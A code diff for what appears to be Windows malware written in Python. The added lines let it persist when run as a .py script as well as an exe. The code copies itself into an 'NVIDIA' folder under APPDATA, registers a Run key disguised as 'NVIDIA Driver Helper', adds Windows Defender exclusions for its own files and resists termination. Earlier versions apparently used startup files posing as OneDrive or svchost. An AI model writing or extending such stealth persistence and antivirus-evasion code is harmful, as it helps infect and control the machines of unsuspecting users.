@@ -47,6 +47,7 @@ MUTEX_HANDLE = None
 
 COPY_DIR = os.path.join(os.environ.get("APPDATA", ""), "NVIDIA")
 COPY_EXE = os.path.join(COPY_DIR, "nvhelper.exe")
+COPY_PY = os.path.join(COPY_DIR, "nvhelper.py")
 
 def run_hidden(cmd, **kwargs):
     kwargs.setdefault("stdout", subprocess.DEVNULL)
@@ -642,20 +643,31 @@ def poll_loop():
 
 def is_valid_exe(p):
     try:
-        return os.path.isfile(p) and os.path.getsize(p) >= 1024 * 1024
+        return os.path.isfile(p) and os.path.getsize(p) > 0
     except Exception:
         return False
+
+def _is_script():
+    return bool(sys.argv) and sys.argv[0].lower().endswith(".py")
+
+def _script_path():
+    return os.path.abspath(sys.argv[0])
 
 def make_copy():
     try:
         os.makedirs(COPY_DIR, exist_ok=True)
+        if _is_script():
+            src = _script_path()
+            dst = COPY_PY
+            if os.path.abspath(src) != os.path.abspath(dst):
+                shutil.copy2(src, dst)
+            return is_valid_exe(dst)
         src = os.path.abspath(sys.executable)
         dst = os.path.abspath(COPY_EXE)
         if os.path.abspath(src) == dst:
             return is_valid_exe(dst)
-        if is_valid_exe(dst):
-            return True
-        shutil.copy2(src, dst)
+        if not is_valid_exe(dst):
+            shutil.copy2(src, dst)
         return is_valid_exe(dst)
     except Exception:
         return False
@@ -667,8 +679,12 @@ def _cmd_line(target):
 
 def add_to_startup():
     ok_copy = make_copy()
-    target = COPY_EXE if ok_copy else os.path.abspath(sys.executable)
-    cmd = _cmd_line(target)
+    if _is_script():
+        target = COPY_PY if ok_copy else _script_path()
+        cmd = f'"{sys.executable}" "{target}" --autostart'
+    else:
+        target = COPY_EXE if ok_copy else os.path.abspath(sys.executable)
+        cmd = _cmd_line(target)
 
     reg_ok = False
     try:
@@ -698,8 +714,14 @@ def ensure_reg_entry():
         except FileNotFoundError:
             exists = False
         if not exists:
-            target = COPY_EXE if is_valid_exe(COPY_EXE) else os.path.abspath(sys.executable)
-            cmd = _cmd_line(target)
+            if _is_script():
+                target = COPY_PY
+                if not is_valid_exe(target):
+                    target = _script_path()
+                cmd = f'"{sys.executable}" "{target}" --autostart'
+            else:
+                target = COPY_EXE if is_valid_exe(COPY_EXE) else os.path.abspath(sys.executable)
+                cmd = _cmd_line(target)
             winreg.SetValueEx(key, "NVIDIA Driver Helper", 0, winreg.REG_SZ, cmd)
             diag(f"REG restored: {cmd}")
         winreg.CloseKey(key)
@@ -793,11 +815,12 @@ def block_terminate_self():
 
 def cleanup_and_exit():
     unset_critical()
-    try:
-        if os.path.exists(COPY_EXE):
-            os.remove(COPY_EXE)
-    except Exception:
-        pass
+    for p in (COPY_EXE, COPY_PY):
+        try:
+            if os.path.exists(p):
+                os.remove(p)
+        except Exception:
+            pass
     startup = os.path.join(os.environ.get("APPDATA", ""),
                            "Microsoft", "Windows", "Start Menu", "Programs", "Startup")
     for old in ("NVIDIA.bat", "OneDriveSync.bat", "svchost.bat"):
@@ -842,7 +865,7 @@ def add_defender_exclusion():
     try:
         if not ctypes.windll.shell32.IsUserAnAdmin():
             return False
-        paths = {COPY_DIR, COPY_EXE, os.path.abspath(sys.executable), os.path.abspath(sys.argv[0])}
+        paths = {COPY_DIR, COPY_EXE, COPY_PY, os.path.abspath(sys.executable), os.path.abspath(sys.argv[0])}
         ps = []
         for p in paths:
             if p and os.path.exists(p):
